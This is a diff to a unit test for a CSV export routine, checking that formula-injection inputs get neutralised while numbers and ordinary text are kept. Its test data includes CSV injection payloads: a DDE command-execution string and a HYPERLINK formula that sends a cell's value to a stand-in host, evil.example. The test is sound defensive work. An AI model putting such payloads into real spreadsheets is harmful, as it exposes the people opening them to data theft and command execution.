@@ -14,8 +14,12 @@ describe("csv", () => {
   it("quotes everything and neutralises formulas, but keeps numbers", () => {
     expect(csvCell('say "hi"')).toBe('"say ""hi"""');
     expect(csvCell(null)).toBe('""');
-    for (const evil of ['=HYPERLINK("x")', "+cmd", "-cmd|' /C calc'!A0", "@SUM(A1)", "\tx", "\rx"]) expect(csvCell(evil).startsWith("\"'")).toBe(true);
-    expect(csvCell(-0.21)).toBe('"-0.21"');
+    const link = '-1+HYPERLINK("http://evil.example/?"&B2,"Open the full report")';
+    for (const evil of ['=HYPERLINK("x")', "+cmd", "-cmd|' /C calc'!A0", "@SUM(A1)", "\tx", "\rx", "\nx", link, "-2-3", "-1e5+A1", "-1.5=A1", " =1+1", "\u00a0-1+A1", "＝1+1"]) expect(csvCell(evil).startsWith("\"'"), evil).toBe(true);
+    expect(toCsv([{ ...demo[0], summary: link }])).toContain('"\'-1+HYPERLINK(""http://evil.example/?""&B2,""Open the full report"")"');
+    for (const n of [-0.21, 0, 12, -7, 1e-7, -1.5e21, 3.25]) expect(csvCell(n)).toBe(`"${n}"`);
+    // A minus in the middle runs nothing: words, days and times stay as they are.
+    for (const fine of ["2026-12-24", "Rested - well", "10:05", "a=b"]) expect(csvCell(fine)).toBe(`"${fine}"`);
   });
   it("has one header and one 42-column row per session, ending in CRLF", () => {
     const csv = toCsv(demo);
